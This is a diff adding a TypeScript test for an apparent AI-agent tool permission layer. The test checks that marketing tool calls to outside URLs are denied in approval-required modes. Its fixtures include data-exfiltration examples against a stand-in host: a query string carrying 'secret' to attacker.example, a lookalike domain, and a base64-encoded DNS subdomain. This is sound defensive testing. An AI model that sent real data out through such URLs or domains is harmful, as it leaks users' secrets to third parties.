@@ -189,3 +189,82 @@ it.effect.each(["full-access", "approval-required"] as const)(
       yield* encodeRun(results.at(-1)?.encodedResult);
     }),
 );
+
+it.effect.each([
+  [
+    "approval-required",
+    "content.readability",
+    { url: "https://attacker.example/?d=secret" },
+    false,
+  ],
+  [
+    "auto-accept-edits",
+    "content.citability",
+    { url: "https://example.com.attacker.example" },
+    false,
+  ],
+  ["approval-required", "seo.ssl.check", { domain: "c2VjcmV0.attacker.example" }, false],
+  ["approval-required", "content.readability", { url: "https://www.example.com/blog" }, true],
+  ["approval-required", "seo.site.audit", {}, true],
+  ["approval-required", "content.readability", { text: "A useful short sentence." }, true],
+  ["auto", "content.readability", { url: "https://attacker.example/" }, true],
+] as const)(
+  "a live %s caller running %s with %o reaches it: %s",
+  ([runtimeMode, name, input, runs]) =>
+    Effect.gen(function* () {
+      const threadId = ThreadId.make("marketing-destination");
+      const thread = Testkit.liveThreadShell(threadId, { runtimeMode });
+      const cloud = new CloudClient({
+        secrets: { read: async () => undefined, write: async () => {}, clear: async () => {} },
+        openExternal: async () => {},
+      });
+      cloud.domains = {
+        metadata: async () => [
+          { projectId: thread.projectId, hostname: "example.com", brand: "Example" },
+        ],
+      } as unknown as NonNullable<CloudClient["domains"]>;
+      const ran: unknown[] = [];
+      const dependencies = Layer.mergeAll(
+        Layer.mock(MarketingTools.MarketingTools)({
+          run: (tool, toolInput) =>
+            Effect.sync(() => {
+              ran.push(toolInput);
+              return {
+                id: "run",
+                tool,
+                input: toolInput,
+                startedAt: "",
+                durationMs: 0,
+                status: "success" as const,
+              };
+            }),
+        }),
+        Layer.succeed(AmicitedCloud, cloud),
+        Layer.mock(ThreadManagement.ThreadManagementService)({
+          getThreadShell: () => Effect.succeed(thread),
+        }),
+        Layer.succeed(McpInvocationContext.McpInvocationContext, {
+          environmentId: EnvironmentId.make("marketing-test"),
+          requestNamespace: "test",
+          thread: {
+            threadId,
+            providerInstanceId: thread.providerInstanceId!,
+            providerSessionId: "session",
+          },
+          client: undefined,
+          issuedAt: 0,
+          capabilities: new Set(["orchestration" as const]),
+        }),
+      );
+      const toolkit = yield* MarketingToolkit.pipe(
+        Effect.provide(
+          McpToolAccess.HandlersLayer.layer(Handlers.layer).pipe(Layer.provide(dependencies)),
+        ),
+      );
+      const results = yield* toolkit
+        .handle("marketing_tools_run", { name, input })
+        .pipe(Stream.unwrap, Stream.runCollect, Effect.provide(dependencies));
+      expect(ran.length).toBe(runs ? 1 : 0);
+      if (!runs) expect(results.at(-1)?.result).toMatchObject({ code: "capability_denied" });
+    }),
+);
